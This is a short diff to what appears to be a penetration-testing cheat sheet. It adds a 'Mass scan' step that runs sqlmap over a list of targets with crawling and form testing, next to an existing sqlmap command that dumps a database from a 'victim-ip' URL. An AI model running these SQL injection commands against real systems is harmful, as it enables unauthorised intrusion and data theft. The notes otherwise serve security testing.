@@ -17,6 +17,10 @@ Ref:
 
 ![image](https://user-images.githubusercontent.com/55306768/70881230-75feab80-1ffe-11ea-8889-fbadfc95471b.png)
 
+### Mass scan
+* sqlmap -m sqlmap-target.txt  --crawl=3 --batch --forms --threads=10
+* sqlmap-target.txt is http://ip1 for each line.
+
 ### Dump database
 * sqlmap -u http://victim-ip/comment.php?id=738 --dbms=mysql --dump --threads=5
 
